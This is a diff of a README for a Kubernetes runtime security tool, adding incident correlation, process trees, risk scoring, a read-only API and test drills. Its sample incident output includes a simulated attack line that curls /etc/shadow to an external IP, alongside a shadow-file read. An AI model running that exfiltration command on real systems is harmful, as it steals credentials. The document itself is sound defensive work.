@@ -4,11 +4,15 @@ A Kubernetes runtime security platform, built in phases.
 
 - **Phase 1** built the data pipeline: Falco-style security events go through an API and a
   queue into Postgres, exactly once.
-- **Phase 2** (this version) teaches the pipeline what it stores. Every event gets the
+- **Phase 2** teaches the pipeline what it stores. Every event gets the
   identity of the workload it came from (Deployment, namespace, node, service account),
   and a rule engine turns raw events into **detections**: a category, an attack stage, a
   score from 0 to 100 and a plain-language reason. A watcher also reports risky pod
   settings (privileged, host mounts, host network and more) as events of their own.
+- **Phase 3** (this version) turns scattered detections into **incidents**. A correlator
+  groups each pod's detections into sessions of activity, rebuilds the process tree behind
+  them, scores the whole incident with a breakdown that adds up, and writes a plain-language
+  explanation. A small read-only API and new `inspect` views show the result.
 
 ```
  simulator ──HTTP──▶ ingest API ──XADD──▶ Redis Stream ──▶ worker ──────────────▶ Postgres
@@ -25,6 +29,15 @@ A Kubernetes runtime security platform, built in phases.
 The worker never talks to Kubernetes: it reads the `workloads` tables the watcher keeps
 current. Real Falco (Phase 6) will replace only the simulator.
 
+Phase 3 sits beside that pipeline and only reads its output:
+
+```
+ Postgres                      correlator (one at a time)            Postgres                  read API (GET only)
+ events + detections ──read──▶ 1. queue: detections with no outcome  incidents, links,   ──read──▶ 127.0.0.1:4100
+ (never written by Phase 3)    2. per pod, in one transaction:       process trees,            inspect incidents
+                                  group, tree, score, explain        risk lines, outcomes
+```
+
 ## Run it
 
 You need **Node.js 20.6 or newer**, **Docker** with the compose plugin, and for Phase 2
@@ -38,7 +51,7 @@ npm run env:init              # creates .env with random API keys and a database
 docker compose up -d --wait   # Redis and Postgres, both healthy
 npm run db:migrate            # creates the tables (safe to run again)
 npm run k8s:up                # kind cluster + 4 demo workloads + the watcher's read-only login (first run: a few minutes)
-npm run dev                   # ingest API, worker and k8s watcher (Ctrl+C stops all three)
+npm run dev                   # ingest, worker, k8s watcher, correlator and read API (Ctrl+C stops all)
 ```
 
 Within seconds the watcher reports the three risky demo pods. In a second terminal:
@@ -56,9 +69,18 @@ npm run inspect -- explain <event_id>            # why did this score 80?
 Without a cluster, `npm run dev` skips the watcher with a warning and everything else works
 as in Phase 1 (events are stored as `missing` or `not_applicable` instead of enriched).
 
-To check everything at once: `npm run e2e` (Phase 1 pipeline) and `npm run e2e:phase2`
-(the whole Phase 2 flow against the cluster). Both use their own database, stream prefix
-and port, so they never touch your data.
+Then turn an attack into an incident (Phase 3):
+
+```bash
+npm run sim -- --scenario kill-chain --pod payments/$POD   # six steps of an attack, one pod
+npm run inspect -- incidents                     # one incident, score 100, four attack stages
+npm run inspect -- incident <first 6+ characters of its id>
+```
+
+To check everything at once: `npm run e2e` (Phase 1 pipeline), `npm run e2e:phase2` (the
+whole Phase 2 flow against the cluster) and `npm run e2e:phase3` (every Phase 3 scenario,
+the rebuild check and the API). Each uses its own database, stream prefix and ports, so
+they never touch your data.
 
 ## The demo cluster
 
@@ -117,6 +139,125 @@ pod is now known, fills in the workload and **rescores** their detections (the
 privileged-workload modifier may now apply). After 10 minutes an event stays `missing`.
 It also runs the rules on events that have none yet (`detected_at` empty) once they are a
 minute old.
+
+## Incidents (Phase 3)
+
+A single detection rarely tells the story. A shell, then `kubectl` asking about the
+cluster, then a read of `/etc/shadow`, then `curl` posting it to a public address: four
+detections, one attack. The **correlator** puts them together.
+
+### How detections become an incident
+
+1. **Work queue.** Every detection gets exactly one **outcome** row: `linked` to an incident,
+   or skipped with a reason (`skipped_low`, `skipped_posture`, `skipped_suppressed`,
+   `skipped_unenriched`, `skipped_cap`, `skipped_error`). A detection with no outcome is
+   waiting. The correlator polls for those every 2 s (`CORRELATOR_POLL_MS`), oldest first.
+2. **Sessions per pod.** A pod's detections are sorted by **event time** and cut wherever the
+   pod was silent for more than `INCIDENT_QUIET_SECONDS` (900). Each stretch of activity is a
+   session. A session becomes an incident only if one detection scores at least
+   `INCIDENT_MIN_OPEN_SCORE` (25); otherwise its detections are `skipped_low`.
+3. **Live updates.** New detections join the open session, a late detection that falls in a
+   silence can **merge** two incidents (the older one survives, the newer one points to it
+   with `merged_into`), and a closed incident that gets a recent late detection is **reopened**.
+   A new incident soon after an earlier one on the same pod links back to it.
+4. **Process tree.** The processes behind the linked detections, by container PID: who started
+   what. A reused PID gets a new generation; a parent seen only as another event's parent is
+   drawn `[in brackets] (inferred)`. At most 500 nodes.
+5. **Risk score** (0 to 100) built from named lines in `rules/scoring.yaml`: the highest
+   detection score, plus points for each extra attack stage, for stages moving forward through
+   the attack order, for repeated rules and for the pod's configuration findings (privileged,
+   host mounts...), capped at 100. Bands: low, medium (25), high (50), critical (75).
+6. **Explanation** from fixed templates, never an AI model: title, summary, timeline, why it
+   matters, what to check, and the limits of the analysis.
+
+Configuration findings from the watcher never open an incident on their own; they add risk to
+incidents on the same pod. Grouping uses only event times and the set of detections, so the
+same detections always give the same incidents, whatever order they arrived in. That is what
+makes `correlate:rebuild` possible.
+
+Only one correlator runs per database (a Postgres advisory lock); a second one exits with a
+clear message. It connects as the `ks_correlator` role, which can read events and detections
+but cannot change them. Each pod's changes are written in one transaction, so a crash redoes
+work instead of half-applying it.
+
+### Reading an incident
+
+```text
+$ npm run inspect -- incident d52fd2e3
+Incident d52fd2e3-4d53-4966-85b6-a64154d00022
+Critical incident on payments/payments-7fbb7fc75c-kwwxv: possible credential theft with outbound command-and-control traffic
+
+Pod payments/payments-7fbb7fc75c-kwwxv (Deployment payments) produced 9 detections across 4 attack stages ...
+
+Risk 100 (critical)
+  base            80  Highest detection: KS-RT-004 scored 80
+  stage_spread   +24  Detections span 4 attack stages (3 beyond the first)
+  progression    +10  Stages move forward through the attack order (2 forward moves)
+  repeat          +6  Rules fired more than once (3 extra occurrences)
+  clamp          -20  Capped at 100 (raw total 120)
+  =              100
+
+Timeline (UTC)
+  2026-12-04 08:00:00  execution            KS-RT-001 Shell started in a container
+      Shell bash started in payments (payments, pod payments-7fbb7fc75c-kwwxv). ...
+  2026-12-04 08:00:09  credential access    KS-RT-004 Sensitive credential file read
+      cat read /etc/shadow in payments (payments).
+  ...
+Process tree (only the processes behind its detections)
+[sh] pid 1 (inferred)
+└─ bash  pid 214  → KS-RT-001 (execution)
+   ├─ kubectl get pods -n payments  pid 217  → KS-RT-012 (discovery)
+   ├─ cat /etc/shadow  pid 220  → KS-RT-004 (credential access)
+   └─ curl -s -X POST --data-binary @/etc/shadow http://203.0.113.9/x  pid 221  → KS-RT-002 (command and control), ...
+```
+
+- **The title** names the worst combination of stages it saw.
+- **The risk lines add up**: start from the top line, add each one, and you get the score.
+  Change the weights in `rules/scoring.yaml` (re-read every 5 s; a broken file is reported
+  and the previous one kept). Existing incidents keep their numbers until they change or you
+  rebuild; `logic_version` on each incident says which scoring they used.
+- **The timeline** shows each rule once per moment, with how often it fired.
+- **The tree** shows only what was reported, not everything that ran in the container.
+
+`npm run inspect -- incidents [--open] [--min-score N]` lists them; `inspect -- tree <id>`
+prints just the tree; `inspect -- incidents --errors` lists detections the correlator gave up
+on after `CORRELATOR_MAX_ATTEMPTS` failures. An id prefix of 6 or more characters is enough.
+
+### Read API
+
+`npm run dev` starts it on `127.0.0.1:4100` (or alone: `npm run api`). It answers **GET only**;
+everything except `/healthz` needs the key from `.env` in the `x-api-key` header.
+
+```bash
+KEY=$(grep '^API_READ_KEY=' .env | cut -d= -f2)
+curl -s http://127.0.0.1:4100/healthz                                             # {"ok":true}
+curl -s -H "x-api-key: $KEY" 'http://127.0.0.1:4100/v1/incidents?status=open&min_score=50&limit=20'
+curl -s -H "x-api-key: $KEY" http://127.0.0.1:4100/v1/incidents/<incident id>       # everything, tree nested
+```
+
+| Endpoint | Returns |
+| --- | --- |
+| `GET /healthz` | `{"ok":true}`, no key, nothing else |
+| `GET /v1/incidents` | Newest first: `items`, the `limit` used and `next_before`. Query: `status` (`open`/`closed`), `namespace`, `min_score`, `limit` (default 50, clamped to `API_MAX_LIMIT`), `before` (pass the previous page's `next_before`) |
+| `GET /v1/incidents/:id` | The incident, its explanation, risk lines in order, linked detections (rule, stage, score, time) and the process tree as nested nodes. A merged incident returns only `{ id, merged_into }` |
+
+Other methods get 405, a missing or wrong key 401, bad input 400 (naming the parameter, never
+echoing it), an unknown id 404 and anything unexpected a generic 500 with a request id. No
+CORS headers, `Cache-Control: no-store`, SELECT-only database role (`ks_api`). Text from
+containers is sanitised; treat every string as plain text, never HTML.
+
+### Rebuild
+
+```bash
+npm run correlate:rebuild                  # dry run: how a rebuild would differ from what is stored
+npm run correlate:rebuild -- --apply       # stop the correlator first; asks for "yes" (or add --yes)
+```
+
+The dry run recomputes every incident from the detections into temporary tables, compares
+them row for row with the stored ones (same links, scores, explanations, trees and outcomes)
+and changes nothing. It should print `RESULT: zero differences`; anything else names the
+incidents and fields that differ, for example after you changed `rules/scoring.yaml`. `--apply`
+refuses while a correlator is running, then replaces all incident tables in one transaction.
 
 ## Detection rules
 
@@ -246,6 +387,9 @@ detected. For a strict mode, set the variable to an empty value.
 | `workloads` | Namespace, pod, owner, node, privileged, container IDs, live or deleted. `--namespace`, `--deleted` |
 | `explain <event_id>` | One event in full, its workload, every detection with its complete score breakdown and reason |
 | `replay` | See above. `--since`, `--rule`, `--dry-run` (default), `--apply` |
+| `incidents` | Phase 3: id, status, score, band, namespace/pod, stages, detections, last activity. `--open`, `--min-score`, `--limit`, `--errors` |
+| `incident <id>` | Title, summary, the risk lines that add up, timeline, why it matters, what to check, process tree |
+| `tree <id>` | Just the process tree |
 
 ## Configuration
 
@@ -270,31 +414,47 @@ safe local defaults, and `.env` (git-ignored) is loaded with Node's `--env-file`
 | `WATCHER_KUBECONFIG` | `.kube/watcher.kubeconfig` (git-ignored) | k8s watcher |
 | `INGEST_URL` | `http://127.0.0.1:4000` | k8s watcher |
 | `CONFIG_CHECK_SKIP_NAMESPACES` | `kube-system,kube-public,kube-node-lease,local-path-storage` | k8s watcher |
+| `CORRELATOR_DATABASE_URL` | `postgres://ks_correlator:<generated>@127.0.0.1:5433/kubeshield` | correlator, `correlate:rebuild` |
+| `API_DATABASE_URL` | `postgres://ks_api:<generated>@127.0.0.1:5433/kubeshield` | read API |
+| `CORRELATOR_POLL_MS`, `CORRELATOR_BATCH_SIZE` | `2000`, `200` | correlator (a full batch starts the next pass at once) |
+| `CORRELATOR_WAIT_ENRICH_SECONDS`, `CORRELATOR_MAX_ATTEMPTS` | `600`, `5` | correlator (wait for enrichment; give up after 5 failures) |
+| `INCIDENT_QUIET_SECONDS`, `INCIDENT_MIN_OPEN_SCORE` | `900`, `25` | correlator, rebuild |
+| `INCIDENT_LINK_BACK_SECONDS`, `INCIDENT_MAX_DETECTIONS` | `3600`, `5000` | correlator, rebuild |
+| `SCORING_FILE` | `rules/scoring.yaml` | correlator, rebuild |
+| `API_HOST`, `API_PORT` | `127.0.0.1`, `4100` | read API (a non-loopback host is logged as a warning) |
+| `API_READ_KEY` | generated by `npm run env:init` (64+ hex characters) | read API |
+| `API_MAX_LIMIT` | `200` | read API |
 | `LOG_LEVEL` | `info` | all |
 
 Postgres is on host port **5433** (not 5432) so it never clashes with a Postgres installed
-on your machine. Redis, Postgres, ingest and the kind API server listen on `127.0.0.1` only.
+on your machine. Redis, Postgres, ingest, the read API and the kind API server listen on
+`127.0.0.1` only. `npm run db:migrate` also creates the `ks_correlator` and `ks_api` roles and
+sets their passwords from the two URLs above.
 
 ## Commands
 
 | Command | What it does |
 | --- | --- |
-| `npm run dev` | Ingest, worker and k8s watcher together, restarting on code changes |
+| `npm run dev` | Ingest, worker, k8s watcher, correlator and read API together, restarting on code changes |
 | `npm run db:migrate` | Applies new files from `db/migrations/` (safe to run repeatedly) |
 | `npm run db:count` | Shows how many events are stored, by rule and priority |
 | `npm run sim -- ...` | The simulator |
-| `npm run inspect -- ...` | Look at events, detections, workloads; explain; replay |
+| `npm run inspect -- ...` | Look at events, detections, workloads, incidents and trees; explain; replay |
+| `npm run api` | The read API alone |
+| `npm run correlate:rebuild` | Compare stored incidents with a fresh computation (`-- --apply` to replace them) |
+| `npm run fixtures:gen` | Regenerates the scenario fixtures in `packages/correlation/fixtures` (a test fails if they are stale) |
 | `npm run k8s:up`, `k8s:down`, `k8s:watcher-kubeconfig` | The local cluster (above) |
 | `npm run test:unit` | Fast tests, no Docker needed |
 | `npm test` | All tests; needs `docker compose up -d`. Uses a separate `kubeshield_test` database |
 | `npm run e2e` | The Phase 1 pipeline end to end, against its own database, port and stream prefix |
 | `npm run e2e:phase2` | Phase 2 end to end against the kind cluster (creates it if missing) |
+| `npm run e2e:phase3` | Phase 3 end to end: every scenario, the rebuild check and the API, with a 20 s quiet period |
 | `npm run build` | Type-checks every package (`tsc -b`, strict mode) |
 | `npm run env:init` | Creates `.env` with generated secrets; on an existing `.env` it only adds missing keys |
 
 ## Breaking it on purpose
 
-Both phases were tested by breaking things while the stack ran. Phase 1: a stopped or
+Every phase was tested by breaking things while the stack ran. Phase 1: a stopped or
 killed worker, a Postgres or Redis outage, poison messages and a 500 per second load lost
 nothing and duplicated nothing. Phase 2:
 
@@ -308,25 +468,48 @@ nothing and duplicated nothing. Phase 2:
 | Least privilege | The watcher identity cannot delete or create pods, read secrets or exec; `get secrets` is Forbidden |
 | Pod deleted, then events with its old container ID | Still enriched from the retained row |
 
+Phase 3:
+
+| Drill | Result |
+| --- | --- |
+| Correlator killed (`kill -9`) halfway through 10,000 detections, then restarted | Every detection ended with exactly one outcome; no duplicate or half-written incident; same incidents as a clean run |
+| A second correlator started | Exited at once with the lock message; the first kept working |
+| Rebuild after the scenarios | `correlate:rebuild` dry run: zero differences |
+| Broken `scoring.yaml` while running | Error logged, old scoring kept; the fix was picked up in under 5 s |
+| A detection committed late, with the lowest id | Picked up and linked after detections created later had already been processed |
+| A late event for a closed incident | Reopened: status open, `reopen_count` 1, explanation updated |
+| One pod's processing forced to fail | After 5 attempts its detections were recorded `skipped_error` and logged; other pods carried on |
+| Postgres stopped while calling the API | Generic 500s with a request id, no stack trace; recovered when Postgres returned |
+| A command line with ANSI codes, newlines, a right-to-left override and `{{7*7}}` | Stored explanation and API response contain only plain, bounded, literal text |
+| Writes as `ks_correlator` and `ks_api` | All refused |
+
+Performance: 10,000 detections across 49 pods, loaded with no outcomes, were all decided
+about 9 s after the correlator started.
+
 ## Repository layout
 
 ```
 packages/shared/      schemas, normalize(), config parser, stream names, workload and detection types
 packages/detection/   the rule engine: plain objects in, detections out (no Redis, Postgres or Kubernetes)
+packages/correlation/ Phase 3 pure logic: sessions, process trees, scoring, explanations, sanitiser; fixtures
 services/ingest/      the HTTP API (app.ts builds it, server.ts listens)
 services/worker/      consumer loop, reclaim, enrichment, detection, rule hot reload, backfill
 services/k8s-watcher/ informers, owner resolution, workload store, configuration checks, emitter
-tools/simulator/      the six scenarios and the CLI (--pod, --container-id)
-tools/inspect/        events, detections, workloads, explain, replay
+services/correlator/  queue, advisory lock, per-pod transactions, scoring hot reload
+services/api/         the read API (GET only)
+tools/simulator/      the scenarios (Phase 3: kill-chain, benign-noise, two-pods, pid-reuse, late-bridge) and the CLI
+tools/inspect/        events, detections, workloads, explain, replay, incidents, incident, tree
+tools/correlate-rebuild/ recompute every incident from detections (dry run by default)
 tools/migrate/        the tiny SQL migration runner and db:count
-db/migrations/        numbered .sql files (001 events, 002 workloads, 003 enrichment, 004 detections, 005 emitted_violations)
-rules/                detections.yaml and suppressions.yaml
+db/migrations/        numbered .sql files (001 events ... 005 emitted_violations; 006 incidents, 007 outcomes, 008 roles, 009 tree detections)
+rules/                detections.yaml, suppressions.yaml and scoring.yaml
 k8s/                  kind cluster, namespaces, demo workloads, the watcher's RBAC
-scripts/              dev.mjs, e2e.sh, e2e-phase2.sh, init-env.sh, k8s-up.sh, k8s-down.sh, watcher-kubeconfig.sh
+scripts/              dev.mjs, e2e.sh, e2e-phase2.sh, e2e-phase3.sh, loadgen.ts, init-env.sh, k8s-up.sh, k8s-down.sh, watcher-kubeconfig.sh
 ```
 
-Services and tools import from `shared` (and `detection`), never from each other. Only the
-k8s watcher imports the Kubernetes client.
+Services and tools import from the packages; the rebuild tool and tests also reuse the
+correlator's store. Only the k8s watcher imports the Kubernetes client: the correlator and the
+API hold no cluster credentials.
 
 ## Troubleshooting
 
@@ -343,11 +526,17 @@ k8s watcher imports the Kubernetes client.
 | An event stays `missing` | Its container ID is unknown to the watcher. Compare `npm run inspect -- workloads` with the event's `container_id` (the first 12 characters after `containerd://`) |
 | `owner_kind` is `Node` for some pods | Expected: control-plane static pods are owned by their node |
 | Cluster looks broken after a reboot | `npm run k8s:down && npm run k8s:up` |
+| Correlator exits: "another correlator ... is already running" | One per database. Stop the other one (`npm run dev` already starts it) |
+| Correlator or API: password authentication failed for `ks_correlator` / `ks_api` | Run `npm run db:migrate`: it sets the role passwords from `.env` |
+| API answers 401 | Send the key in the `x-api-key` header (never in the URL); it is `API_READ_KEY` in `.env` |
+| `correlate:rebuild -- --apply` refuses | A correlator is running against that database; stop it first |
+| Dry run shows `processes` or `status` differences | Trees from before migration 009, or no correlator has swept recently. `--apply` refreshes them |
+| An incident never appears for an attack | Each detection's outcome says why: `npm run inspect -- incidents --errors`, or check for `skipped_low` (no detection scored 25+) |
 | Everything is slow or failing | Run `docker compose ps` first. Half of all errors are "the database is not running" |
 
-## Not in Phase 2
+## Not in Phase 3
 
-Grouping detections into incidents, process trees and timelines (Phase 3), the dashboard
-and logins (Phase 4), alerts and automated responses (Phase 5), real Falco and the platform
-running inside the cluster (Phase 6). Learning normal behaviour per workload and a rate
-limit on the API are not implemented.
+The dashboard and logins (Phase 4), alerts and automated responses (Phase 5), real Falco and
+the platform running inside the cluster (Phase 6). Incidents are per pod: an attack that moves
+between pods shows up as separate incidents, and the read API has no rate limit. Learning
+normal behaviour per workload is not implemented.
